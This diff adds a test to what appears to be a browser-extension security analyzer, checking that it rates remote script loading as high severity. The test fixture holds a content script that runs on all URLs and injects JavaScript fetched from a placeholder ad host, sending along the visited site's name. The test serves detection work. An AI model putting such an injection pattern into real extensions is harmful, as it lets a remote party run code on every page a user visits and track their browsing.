@@ -154,6 +154,19 @@ def test_base64_json_data_is_not_a_code_payload(analyze):
     assert "1 base64 block(s)" in f.description and "steal" in f.description
 
 
+def test_remote_script_with_a_fixed_host_is_confirmed(analyze):
+    report = analyze({
+        "manifest.json": {**MV3, "name": "x", "content_scripts": [{"matches": ["<all_urls>"], "js": ["cs.js"]}]},
+        "cs.js": "const s = document.createElement('script'); s.src = 'https://ads.example.net/i.js?site=' + location.hostname;"
+                 " document.head.appendChild(s); const t = document.createElement('script');"
+                 " t.src = 'https://' + location.hostname.split('.')[0] + '.example.net/x.js'; document.head.appendChild(t);",
+    })  # fmt: skip
+    loads = {f.title: f for f in report.findings if f.rule_id in ("REMOTE_SCRIPT_LOAD", "DYNAMIC_SCRIPT_LOAD")}
+    fixed = next(f for t, f in loads.items() if "ads.example.net" in t)
+    assert (fixed.severity, fixed.confidence) == (Severity.HIGH, Confidence.CONFIRMED)
+    assert all(f.confidence != Confidence.CONFIRMED for t, f in loads.items() if "ads.example.net" not in t)
+
+
 def test_minified_library_is_not_obfuscation(analyze):
     lib = "/*! jQuery v3.7.1 | (c) OpenJS Foundation */\n" + "!function(e,t){var n=" + "e.x+t.y;" * 800 + "}(window);"
     report = analyze({
